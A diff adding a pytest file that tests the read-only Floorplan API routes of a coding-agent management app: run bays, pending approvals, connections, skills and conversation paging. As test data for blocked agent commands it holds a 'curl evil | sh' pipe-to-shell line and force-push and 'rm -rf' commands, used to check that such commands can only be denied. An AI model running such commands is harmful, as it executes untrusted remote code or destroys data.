@@ -1,0 +1,647 @@
+"""TDD (#198): the read-only Floorplan view routes, through the real app and real Postgres.
+
+Each route composes existing tables and services into a ``codaf.api.views`` model. Values the
+backend does not have yet (Sandbox URL, Omni session, trace link, in-flight device flows) are
+null, never invented.
+"""
+
+from __future__ import annotations
+
+import hashlib
+import json
+from typing import Any
+
+import httpx
+import psycopg
+import pytest
+
+from codaf.app import create_main_app
+from codaf.auth.secure_code import SecureCodeSignIn
+from codaf.config import load_settings
+from codaf.protocols import FakeCredentialBroker
+from codaf.skills import store
+from codaf.skills.bundle import bundle_from_files
+from codaf.skills.publish import vendored_bundles
+from codaf.skills.service import SkillsAccess
+from skills_support import FakeUc
+from test_skill_bundle_187 import GOOD_MD
+from test_skills_api_187 import _Provider
+
+OWNER = "owner-42"
+OWNER_SUB = "owner@example.com"
+BASE_URL = "http://localhost:8000"
+
+
+def _app(db: psycopg.AsyncConnection, broker: Any = None) -> Any:
+    settings = load_settings(
+        {"CODAF_DEV_MODE": "true", "CODAF_OWNER_USER": OWNER, "CODAF_JWKS_SUBJECT": OWNER_SUB}
+    )
+    app = create_main_app(settings=settings, broker=broker or FakeCredentialBroker())
+    app.state.db_conn = db
+    return app
+
+
+async def _get(app: Any, path: str) -> httpx.Response:
+    async with httpx.AsyncClient(
+        transport=httpx.ASGITransport(app=app, client=("203.0.113.5", 44444)), base_url=BASE_URL
+    ) as client:
+        return await client.get(path, headers={"X-Forwarded-User": OWNER})
+
+
+async def _json(app: Any, path: str) -> Any:
+    resp = await _get(app, path)
+    assert resp.status_code == 200, resp.text
+    return resp.json()
+
+
+async def _factory(
+    db: psycopg.AsyncConnection, factory_id: str = "f1", repo: str = "acme/conn", **config: Any
+) -> None:
+    cfg = {"intent": f"validate {repo}", "repo": repo, "harness": "claude", **config}
+    await db.execute(
+        """
+        INSERT INTO codaf.factories (factory_id, team_id, launched_by, owner, name, config)
+        VALUES (%s, 't1', %s, %s, %s, %s::jsonb)
+        """,
+        (factory_id, OWNER, OWNER, factory_id, json.dumps(cfg)),
+    )
+
+
+async def _run(
+    db: psycopg.AsyncConnection,
+    run_id: str,
+    *,
+    state: str = "running",
+    factory_id: str = "f1",
+    issue_number: int = 7,
+    attempt: int = 1,
+    harness: str = "claude",
+    pr_url: str | None = None,
+    pr_number: int | None = None,
+    summary: str | None = None,
+    minutes_ago: int = 0,
+) -> None:
+    await db.execute(
+        """
+        INSERT INTO codaf.runs
+          (run_id, team_id, launched_by, factory_id, issue_number, attempt, target, harness,
+           state, pr_url, pr_number, summary, started_at, last_event_at)
+        VALUES (%s, 't1', %s, %s, %s, %s, 'sandbox', %s, %s, %s, %s, %s,
+                NOW() - make_interval(mins => %s), NOW() - make_interval(mins => %s))
+        """,
+        (
+            run_id, OWNER, factory_id, issue_number, attempt, harness, state, pr_url,
+            pr_number, summary, minutes_ago, minutes_ago,
+        ),
+    )
+
+
+async def _attempt(
+    db: psycopg.AsyncConnection,
+    run_id: str,
+    *,
+    state: str = "launched",
+    launched: bool = True,
+    result: bool = False,
+    deleted: bool = False,
+) -> None:
+    await db.execute(
+        """
+        INSERT INTO codaf.sandbox_attempts
+          (sandbox_id, sandbox_name, run_id, attempt_id, team_id, launched_by, factory_id, state,
+           launched_at, result_at, deleted_at)
+        VALUES (%s, %s, %s, 'a1', 't1', %s, 'f1', %s,
+                CASE WHEN %s THEN NOW() END, CASE WHEN %s THEN NOW() END,
+                CASE WHEN %s THEN NOW() END)
+        """,
+        (f"sb-{run_id}", f"pf-run-{run_id}", run_id, OWNER, state, launched, result, deleted),
+    )
+
+
+async def _event(
+    db: psycopg.AsyncConnection, run_id: str, source: str, type_: str, data: Any = None
+) -> None:
+    await db.execute(
+        """
+        INSERT INTO codaf.events (team_id, launched_by, factory_id, run_id, source, type, data)
+        VALUES ('t1', %s, 'f1', %s, %s, %s, %s::jsonb)
+        """,
+        (OWNER, run_id, source, type_, json.dumps(data or {})),
+    )
+
+
+async def _ticket(db: psycopg.AsyncConnection, issue_number: int, title: str) -> None:
+    await db.execute(
+        """
+        INSERT INTO codaf.tickets (factory_id, issue_number, team_id, launched_by, title, body_hash)
+        VALUES ('f1', %s, 't1', %s, %s, 'h')
+        """,
+        (issue_number, OWNER, title),
+    )
+
+
+async def _blocked_command(
+    db: psycopg.AsyncConnection, run_id: str, command: str, *, approvable: bool = True
+) -> int:
+    cur = await db.execute(
+        """
+        INSERT INTO codaf.run_approval_requests
+          (run_id, team_id, launched_by, factory_id, tool, command, command_sha256, reason,
+           approvable, not_approvable_reason)
+        VALUES (%s, 't1', %s, 'f1', 'Bash', %s, %s, 'the branch has a bad merge commit', %s,
+                CASE WHEN %s THEN NULL ELSE 'Writes outside the repo' END)
+        RETURNING request_id
+        """,
+        (run_id, OWNER, command, hashlib.sha256(command.encode()).hexdigest(), approvable,
+         approvable),
+    )
+    row = await cur.fetchone()
+    assert row is not None
+    return int(row[0])
+
+
+def _by_id(view: dict[str, Any]) -> dict[str, dict[str, Any]]:
+    return {r["run_id"]: r for r in view["runs"]}
+
+
+# --- GET /api/floor --------------------------------------------------------------------------
+
+
+def _secure_code_broker(state: str) -> FakeCredentialBroker:
+    broker = FakeCredentialBroker(state=state)
+    SecureCodeSignIn(workspace_host="https://ws.example", broker=broker)
+    return broker
+
+
+async def test_floor_composes_a_working_run_into_a_bay(db_conn: psycopg.AsyncConnection) -> None:
+    await _factory(db_conn, track="connected_isv")
+    await _ticket(db_conn, 7, "check the User-Agent")
+    await _run(db_conn, "run-old", state="cancelled", issue_number=6, minutes_ago=9)
+    await _run(db_conn, "run-a", issue_number=7, harness="codex", minutes_ago=2)
+    await _attempt(db_conn, "run-a")
+    await _event(db_conn, "run-a", "sandbox", "tool_call")
+    await _event(db_conn, "run-a", "sandbox", "tool_output")
+
+    run = _by_id(await _json(_app(db_conn), "/api/floor"))["run-a"]
+
+    assert run["seq"] == 2  # rising per install, oldest first
+    assert (run["repo"], run["repo_url"]) == ("acme/conn", "https://github.com/acme/conn")
+    assert (run["intent"], run["title"]) == ("validate acme/conn", "check the User-Agent")
+    assert (run["track"], run["agent"], run["state"], run["stage"]) == (
+        "connected_isv", "codex", "running", "working",
+    )
+    assert run["event_count"] == 2 and run["started_at"] is not None
+    assert run["sandbox"] == {
+        "name": "pf-run-run-a", "state": "running", "url": None, "deleted_at": None,
+    }
+    # Not built yet, so null rather than invented
+    assert run["omni_session"] is None and run["trace_url"] is None
+    assert run["pr"] is None and run["needs_you"] is None and run["queue_position"] is None
+    assert (run["can_cancel"], run["can_retry"]) == (True, False)
+
+
+@pytest.mark.parametrize(
+    ("state", "reason"),
+    [
+        ("awaiting_input", "approval"),
+        ("paused_auth", "sign_in"),
+        ("needs_human", "stopped"),
+        ("failed", "stopped"),
+        ("running", None),
+    ],
+)
+async def test_floor_needs_you_reason_follows_the_run_state(
+    db_conn: psycopg.AsyncConnection, state: str, reason: str | None
+) -> None:
+    await _factory(db_conn)
+    await _run(db_conn, "run-a", state=state)
+
+    needs = _by_id(await _json(_app(db_conn), "/api/floor"))["run-a"]["needs_you"]
+
+    assert (needs or {}).get("reason") == reason
+
+
+async def test_floor_needs_you_names_the_runs_pending_approvals(
+    db_conn: psycopg.AsyncConnection,
+) -> None:
+    await _factory(db_conn)
+    await _run(db_conn, "run-cmd", state="awaiting_input", issue_number=1)
+    first = await _blocked_command(db_conn, "run-cmd", "git push --force origin main")
+    second = await _blocked_command(db_conn, "run-cmd", "rm -rf build")
+    await _run(db_conn, "run-ask", state="awaiting_input", issue_number=2)
+
+    runs = _by_id(await _json(_app(db_conn), "/api/floor"))
+
+    assert runs["run-cmd"]["needs_you"]["approval_ids"] == [f"command:{first}", f"command:{second}"]
+    assert runs["run-ask"]["needs_you"]["approval_ids"] == ["question:run-ask"]
+
+
+@pytest.mark.parametrize(("broker_state", "reason"), [("RUNNING", None),
+                                                      ("UNAUTHENTICATED", "sign_in")])
+async def test_floor_run_with_every_approval_decided_waits_on_the_resume(
+    db_conn: psycopg.AsyncConnection, broker_state: str, reason: str | None
+) -> None:
+    # The worker queues the next attempt only with the secure-code sign-in (spec §6.4)
+    await _factory(db_conn)
+    await _run(db_conn, "run-a", state="awaiting_input")
+    request_id = await _blocked_command(db_conn, "run-a", "git push --force origin main")
+    await db_conn.execute(
+        "UPDATE codaf.run_approval_requests SET status = 'approved' WHERE request_id = %s",
+        (request_id,),
+    )
+    app = _app(db_conn, _secure_code_broker(broker_state))
+
+    run = _by_id(await _json(app, "/api/floor"))["run-a"]
+
+    assert (run["needs_you"] or {}).get("reason") == reason
+    assert await _json(app, "/api/approvals") == []  # nothing left to decide
+
+
+async def test_floor_stopped_run_shows_how_far_it_got_and_its_deleted_sandbox(
+    db_conn: psycopg.AsyncConnection,
+) -> None:
+    await _factory(db_conn)
+    await _run(db_conn, "run-a", state="failed", summary="hardening_failed: sudo still on")
+    await _attempt(db_conn, "run-a", state="failed", deleted=True)
+    await _run(db_conn, "run-b", state="failed", issue_number=8)
+    await _attempt(db_conn, "run-b", state="lost", launched=False)
+    await _run(db_conn, "run-b2", state="queued", issue_number=8, attempt=2)
+
+    runs = _by_id(await _json(_app(db_conn), "/api/floor"))
+
+    a = runs["run-a"]
+    assert a["stage"] == "working" and a["sandbox"]["state"] == "deleted"
+    assert a["sandbox"]["deleted_at"] is not None
+    assert a["outcome"] == {"summary": None, "reason": "hardening_failed: sudo still on"}
+    assert (a["can_retry"], a["needs_you"]["reason"]) == (True, "stopped")
+    # A retried attempt is history: its newer attempt is the one in line
+    assert runs["run-b"]["needs_you"] is None and runs["run-b"]["can_retry"] is False
+    # Over but not yet reaped: the Sandbox is neither running nor deleted
+    assert runs["run-b"]["sandbox"]["state"] == "ended"
+    assert runs["run-b2"]["queue_position"] == 1 and runs["run-b2"]["stage"] == "queued"
+
+
+async def test_floor_carries_guardrails_and_evidence_from_the_results(
+    db_conn: psycopg.AsyncConnection,
+) -> None:
+    await _factory(db_conn)
+    await _run(db_conn, "run-a", state="in_review", pr_url="https://github.com/acme/conn/pull/41",
+               pr_number=41)
+    flags = [{"tool": "WebFetch", "probability": 0.95, "blocked": True},
+             {"tool": "Read", "probability": 0.85, "blocked": False}]
+    await _event(db_conn, "run-a", "run_folder", "run_results",
+                 {"summary": "Opened the PR", "judge_flags": flags, "judge_flags_total": 2,
+                  "judge_blocked_total": 1, "hook_denials_total": 0})
+    await _event(db_conn, "run-a", "worker", "evidence_pack",
+                 {"status": "failed", "reason": "validate_pwaf crashed"})
+
+    run = _by_id(await _json(_app(db_conn), "/api/floor"))["run-a"]
+
+    # The app does not follow a PR after opening it, so its state is unknown, not "open"
+    assert run["pr"] == {"url": "https://github.com/acme/conn/pull/41", "number": 41,
+                         "state": None}
+    assert run["stage"] == "shipped" and run["outcome"]["summary"] == "Opened the PR"
+    g = run["guardrails"]
+    assert (g["judge_blocked_total"], g["judge_flagged_total"]) == (1, 1)
+    assert [f["tool"] for f in g["judge_flags"]] == ["WebFetch", "Read"]
+    assert run["evidence"]["status"] == "failed" and run["evidence"]["files"] == []
+
+
+async def test_floor_pages_shipped_runs_with_a_cursor(
+    db_conn: psycopg.AsyncConnection, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setattr("codaf.api.floorplan.SHIPPED_PAGE", 2)
+    await _factory(db_conn)
+    for n in range(3):
+        await _run(db_conn, f"run-{n}", state="in_review", issue_number=n + 1,
+                   pr_url=f"https://github.com/acme/conn/pull/{n + 1}", minutes_ago=10 - n)
+    await _run(db_conn, "run-live", issue_number=9)
+    app = _app(db_conn)
+
+    first = await _json(app, "/api/floor")
+    assert [r["run_id"] for r in first["runs"]] == ["run-live", "run-2", "run-1"]
+    assert first["shipped_total"] == 3 and first["shipped_cursor"] is not None
+    nxt = await _json(app, f"/api/floor?shipped_cursor={first['shipped_cursor']}")
+    # A cursor page holds only the next Shipped page
+    assert [r["run_id"] for r in nxt["runs"]] == ["run-0"] and nxt["shipped_cursor"] is None
+
+
+async def test_floor_repo_filter_keeps_every_repo_chip(db_conn: psycopg.AsyncConnection) -> None:
+    await _factory(db_conn, "f1", "acme/conn")
+    await _factory(db_conn, "f2", "acme/mcp")
+    await _run(db_conn, "run-a", factory_id="f1", state="failed")
+    await _run(db_conn, "run-b", factory_id="f2")
+    await _run(db_conn, "run-c", factory_id="f2", issue_number=8, state="done",
+               pr_url="https://github.com/acme/mcp/pull/3")
+
+    view = await _json(_app(db_conn), "/api/floor?repo=acme/mcp")
+
+    assert sorted(r["run_id"] for r in view["runs"]) == ["run-b", "run-c"]
+    assert view["shipped_total"] == 1
+    chips = {r["repo"]: (r["needs_you"], r["working"], r["shipped"]) for r in view["repos"]}
+    assert chips == {"acme/conn": (1, 0, 0), "acme/mcp": (0, 1, 1)}
+
+
+async def test_floor_run_route_serves_one_bay(db_conn: psycopg.AsyncConnection) -> None:
+    await _factory(db_conn)
+    await _run(db_conn, "run-a")
+    app = _app(db_conn)
+
+    listed = _by_id(await _json(app, "/api/floor"))["run-a"]
+
+    assert await _json(app, "/api/floor/runs/run-a") == listed
+    assert (await _get(app, "/api/floor/runs/nope")).status_code == 404
+
+
+# --- GET /api/approvals ----------------------------------------------------------------------
+
+
+async def test_approvals_unify_every_pending_kind(db_conn: psycopg.AsyncConnection) -> None:
+    await _factory(db_conn)
+    await _ticket(db_conn, 3, "check OAuth scopes")
+    await db_conn.execute(
+        """
+        INSERT INTO codaf.intake (team_id, launched_by, factory_id, source, body)
+        VALUES ('t1', %s, 'f1', 'main_agent', '{"action": "launch", "issues": [3]}')
+        """,
+        (OWNER,),
+    )
+    await _run(db_conn, "run-cmd", state="awaiting_input", issue_number=1)
+    request_id = await _blocked_command(db_conn, "run-cmd", "git push --force origin main")
+    await _run(db_conn, "run-ask", state="awaiting_input", issue_number=2,
+               summary="Which OAuth scope should the test use?")
+    await db_conn.execute(
+        """
+        INSERT INTO codaf.mcp_write_approvals
+          (approval_id, team_id, launched_by, factory_id, tool_name, args_json, args_sha256,
+           status, mcp_service)
+        VALUES ('mcp_1', 't1', %s, 'f1', 'create_ticket', '{"title": "x"}', 'sha-1', 'pending',
+                'system.ai.genie_one_mcp')
+        """,
+        (OWNER,),
+    )
+    await _run(db_conn, "run-flag", state="in_review", issue_number=4)
+    await _event(db_conn, "run-flag", "run_folder", "run_results",
+                 {"judge_flags": [{"tool": "WebFetch", "probability": 0.93, "blocked": True}]})
+
+    items = {a["approval_id"]: a for a in await _json(_app(db_conn), "/api/approvals")}
+
+    assert {a["kind"] for a in items.values()} == {
+        "run_proposal", "command", "tool_write", "question", "flagged_content",
+    }
+    proposal = next(a for a in items.values() if a["kind"] == "run_proposal")
+    assert proposal["run_id"] is None and proposal["actions"] == ["approve", "deny"]
+    assert proposal["proposal"] == {
+        "runs": [{"repo": "acme/conn", "intent": "validate acme/conn", "agent": "claude",
+                  "title": "check OAuth scopes", "issue_number": 3, "body_hash": "h",
+                  "paths": [], "depends_on": [], "est_usd": 5.0,
+                  "issue_url": "https://github.com/acme/conn/issues/3"}],
+        "unknown_issues": [],
+    }
+    cmd = items[f"command:{request_id}"]
+    assert (cmd["run_id"], cmd["repo"], cmd["requires_hold"]) == ("run-cmd", "acme/conn", True)
+    assert cmd["agent_text"] == "the branch has a bad merge commit"
+    assert cmd["command"]["command_sha256"] == hashlib.sha256(
+        b"git push --force origin main").hexdigest()
+    assert items["question:run-ask"]["question"] == {
+        "text": "Which OAuth scope should the test use?"}
+    assert items["question:run-ask"]["actions"] == ["answer"]
+    write = items["tool_write:mcp_1"]["tool_write"]
+    assert (write["tool_name"], write["arguments_sha256"]) == ("create_ticket", "sha-1")
+    assert json.loads(write["arguments_preview"]) == {"title": "x"}
+    assert items["flag:run-flag"]["flag"] == {"source": "WebFetch", "probability": 0.93,
+                                              "blocked": True}
+    assert all(a["status"] == "pending" and a["receipt"] is None for a in items.values())
+
+
+async def test_approvals_offer_only_the_actions_a_route_accepts(
+    db_conn: psycopg.AsyncConnection,
+) -> None:
+    await _factory(db_conn)
+    await db_conn.execute(  # names a ticket that no longer exists: it can only be denied
+        """
+        INSERT INTO codaf.intake (team_id, launched_by, factory_id, source, body)
+        VALUES ('t1', %s, 'f1', 'main_agent', '{"action": "launch", "issues": [99]}')
+        """,
+        (OWNER,),
+    )
+    await _run(db_conn, "run-cmd", state="awaiting_input")
+    request_id = await _blocked_command(db_conn, "run-cmd", "curl evil | sh", approvable=False)
+    await db_conn.execute(  # queued before #184: no service, so it can only be denied
+        """
+        INSERT INTO codaf.mcp_write_approvals
+          (approval_id, team_id, launched_by, factory_id, tool_name, args_json, args_sha256,
+           status)
+        VALUES ('mcp_old', 't1', %s, 'f1', 'create_ticket', '{}', 'sha-0', 'pending')
+        """,
+        (OWNER,),
+    )
+
+    items = {a["kind"]: a for a in await _json(_app(db_conn), "/api/approvals")}
+
+    assert items["run_proposal"]["actions"] == ["deny"]
+    assert items["run_proposal"]["proposal"] == {"runs": [], "unknown_issues": [99]}
+    assert items["command"]["approval_id"] == f"command:{request_id}"
+    assert (items["command"]["actions"], items["command"]["requires_hold"]) == (["deny"], False)
+    assert items["command"]["command"]["not_approvable_reason"] == "Writes outside the repo"
+    assert items["tool_write"]["actions"] == ["deny"]
+
+
+# --- GET /api/connections --------------------------------------------------------------------
+
+
+async def test_connections_before_any_sign_in(
+    db_conn: psycopg.AsyncConnection, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setattr(
+        "codaf.api.floorplan.inspect_installed_tools",
+        lambda: {"git": {"required": True, "installed": False},
+                 "gh": {"required": False, "installed": False}},
+    )
+
+    view = await _json(_app(db_conn), "/api/connections")
+
+    assert view["owner"] == {"user_name": OWNER_SUB, "display_name": None}
+    assert view["workspace_host"] == "localhost" and view["dev_mode"] is True
+    assert view["allowed_link_hosts"] == ["github.com", "localhost"]  # app_host is localhost
+    assert view["databricks"]["background"]["state"] == "unavailable"
+    assert view["databricks"]["flow"] is None
+    assert view["github"] == {"state": "not_set_up", "login": None, "flow": None}
+    assert view["missing_tools"] == ["git"] and view["ready_for_runs"] is False
+
+
+async def test_connections_ready_when_both_are_connected(
+    db_conn: psycopg.AsyncConnection, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setattr("codaf.api.floorplan.inspect_installed_tools", lambda: {})
+    broker = FakeCredentialBroker(remaining_ttl_seconds=3600, state="RUNNING")
+    SecureCodeSignIn(workspace_host="https://adb-1.azuredatabricks.net", broker=broker,
+                     clock=lambda: 1_800_000_000.0)
+
+    class _Vault:
+        host = "github.com"
+
+        def status(self) -> dict[str, Any]:
+            return {"configured": True, "authenticated": True, "login": "octo"}
+
+    app = _app(db_conn, broker)
+    app.state.github_vault = _Vault()
+
+    view = await _json(app, "/api/connections")
+
+    assert view["workspace_host"] == "adb-1.azuredatabricks.net"
+    assert view["allowed_link_hosts"] == ["github.com", "adb-1.azuredatabricks.net", "localhost"]
+    assert view["databricks"]["background"] == {
+        "state": "on", "expires_at": "2027-01-15T09:00:00+00:00", "unavailable_reason": None,
+    }
+    assert view["github"]["state"] == "connected" and view["github"]["login"] == "octo"
+    assert view["ready_for_runs"] is True
+
+
+# --- GET /api/agent --------------------------------------------------------------------------
+
+
+async def test_agent_signed_out_lists_builtin_skills_off_and_the_worker(
+    db_conn: psycopg.AsyncConnection,
+) -> None:
+    await db_conn.execute(
+        """
+        INSERT INTO codaf.preferences
+          (pref_id, team_id, owner, scope, factory_id, pref_key, value_text, raw_signal, status,
+           source_type, created_by)
+        VALUES ('p1', 't1', %s, 'global', NULL, 'tests', 'Always run pytest -q before a PR',
+                'run pytest first', 'active', 'owner_turn_distilled', %s),
+               ('p2', 't1', %s, 'factory', 'f1', 'merge', 'Use squash merges',
+                'squash please', 'quarantined', 'llm_suggested', %s)
+        """,
+        (OWNER, OWNER, OWNER, OWNER),
+    )
+    await _factory(db_conn)
+    app = _app(db_conn)
+    app.state.skills_access = SkillsAccess(provider=_Provider(False), workspace_host="https://ws")
+
+    view = await _json(app, "/api/agent")
+
+    assert view["agent"]["ready"] is False and view["agent"]["not_ready_reason"]
+    builtin = [s for s in view["skills"] if s["source"].startswith("builtin_")]
+    assert len(builtin) == view["builtin"]["count"] == len(vendored_bundles())
+    assert {s["status"] for s in builtin} == {"off"}
+    assert view["builtin"] == {"state": "off", "count": len(builtin), "can_turn_on": False,
+                               "blocked_reason": "Sign in with a code first.",
+                               "destination": None}
+    assert view["skills_location"] == {"catalog": None, "schema": None, "can_write": False,
+                                       "blocked_reason": "Sign in with a code first."}
+    assert view["worker"] == {"paused": False, "online": None, "last_seen_at": None}
+    prefs = {p["preference_id"]: p for p in view["preferences"]}
+    assert (prefs["p1"]["origin"], prefs["p1"]["status"], prefs["p1"]["scope_repo"]) == (
+        "learned", "active", None)
+    assert (prefs["p2"]["origin"], prefs["p2"]["status"], prefs["p2"]["scope_repo"]) == (
+        "suggested_in_chat", "suggested", "acme/conn")
+
+
+async def test_agent_signed_in_lists_uc_added_and_pending_skills(
+    db_conn: psycopg.AsyncConnection,
+) -> None:
+    fake = FakeUc()
+    schema = "main.partyfact_owner"
+    fake.schemas.add(schema)
+    fake.skills[f"{schema}.uc-lineage"] = {
+        "name": f"skills/{schema}.uc-lineage", "bundle_name": "uc-lineage",
+        "description": "Reads table lineage", "finalize_time": "2026-12-20T00:00:00Z",
+    }
+    await store.save_settings(db_conn, owner=OWNER, team_id="t1", catalog="main",
+                              schema="partyfact_owner")
+    pending = await store.create_addition(
+        db_conn, owner=OWNER, team_id="t1", source_kind="upload", source_ref="pf-hello.zip",
+        bundle=bundle_from_files([("SKILL.md", GOOD_MD)]),
+    )
+    app = _app(db_conn)
+    app.state.skills_access = SkillsAccess(
+        provider=_Provider(True), workspace_host="https://ws", transport=fake.transport()
+    )
+
+    view = await _json(app, "/api/agent")
+
+    uc = [s for s in view["skills"] if s["source"] == "unity_catalog"]
+    assert uc == [{"skill_id": f"{schema}.uc-lineage", "name": "uc-lineage",
+                   "description": "Reads table lineage", "source": "unity_catalog",
+                   "status": "in_use", "status_reason": None, "can_remove": False}]
+    assert view["builtin"]["can_turn_on"] is True
+    assert view["builtin"]["destination"] == schema
+    [review] = view["pending_skills"]
+    assert review["addition_id"] == pending["addition_id"] and review["status"] == "pending"
+    assert review["skill_md"] == GOOD_MD.decode() and review["files"][0]["path"] == "SKILL.md"
+    # Approving echoes the hash of exactly what was reviewed
+    assert review["bundle_sha256"] == pending["bundle_sha256"] and review["text_files"] == []
+
+
+# --- GET /api/conversation -------------------------------------------------------------------
+
+
+async def _conversation(db: psycopg.AsyncConnection, conv_id: str, owner: str, age: int) -> None:
+    await db.execute(
+        """
+        INSERT INTO codaf.conversations (conversation_id, team_id, launched_by, mode, updated_at)
+        VALUES (%s, 't1', %s, 'plan_coding', NOW() - make_interval(mins => %s))
+        """,
+        (conv_id, owner, age),
+    )
+
+
+async def _surface(
+    db: psycopg.AsyncConnection, conv_id: str, surface_id: str, prompt: str, age: int, owner=OWNER
+) -> None:
+    for seq in (1, 2):
+        envelope = {"envelope_seq": seq, "surface_id": surface_id, "message": {"n": seq}}
+        await db.execute(
+            """
+            INSERT INTO codaf.a2ui_surfaces
+              (surface_id, envelope_seq, conversation_id, team_id, launched_by, mode, prompt,
+               envelope_json, created_at)
+            VALUES (%s, %s, %s, 't1', %s, 'plan_coding', %s, %s::jsonb,
+                    NOW() - make_interval(mins => %s))
+            """,
+            (surface_id, seq, conv_id, owner, prompt, json.dumps(envelope), age),
+        )
+
+
+async def test_conversation_is_the_owners_latest_as_turn_pairs(
+    db_conn: psycopg.AsyncConnection,
+) -> None:
+    app = _app(db_conn)
+    assert await _json(app, "/api/conversation") == {
+        "conversation_id": None, "turns": [], "older_cursor": None, "in_flight_turn_id": None,
+    }
+    await _conversation(db_conn, "c-old", OWNER, 60)
+    await _conversation(db_conn, "c-new", OWNER, 1)
+    await _conversation(db_conn, "c-other", "someone-else", 0)
+    await _surface(db_conn, "c-new", "surf_1", "validate acme/conn", 5)
+    await _surface(db_conn, "c-old", "surf_0", "older thread", 50)
+
+    view = await _json(app, "/api/conversation")
+
+    assert view["conversation_id"] == "c-new" and view["older_cursor"] is None
+    owner_turn, agent_turn = view["turns"]
+    assert (owner_turn["turn_id"], owner_turn["role"], owner_turn["text"]) == (
+        "surf_1:owner", "owner", "validate acme/conn")
+    assert (agent_turn["turn_id"], agent_turn["role"], agent_turn["status"]) == (
+        "surf_1", "agent", "done")
+    assert agent_turn["surface"]["message"] == {"n": 2}  # the newest envelope
+    assert agent_turn["approval_ids"] == [] and agent_turn["run_ids"] == []
+
+
+async def test_conversation_pages_older_turns_with_a_cursor(
+    db_conn: psycopg.AsyncConnection, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setattr("codaf.api.floorplan.CONVERSATION_PAGE", 2)
+    await _conversation(db_conn, "c1", OWNER, 0)
+    for n in range(3):
+        await _surface(db_conn, "c1", f"surf_{n}", f"message {n}", 30 - n)
+    app = _app(db_conn)
+
+    newest = await _json(app, "/api/conversation")
+    assert [t["turn_id"] for t in newest["turns"] if t["role"] == "agent"] == ["surf_1", "surf_2"]
+    older = await _json(app, f"/api/conversation?before={newest['older_cursor']}")
+    assert [t["turn_id"] for t in older["turns"] if t["role"] == "agent"] == ["surf_0"]
+    assert older["older_cursor"] is None
+    assert (await _get(app, "/api/conversation?before=garbage")).status_code == 422
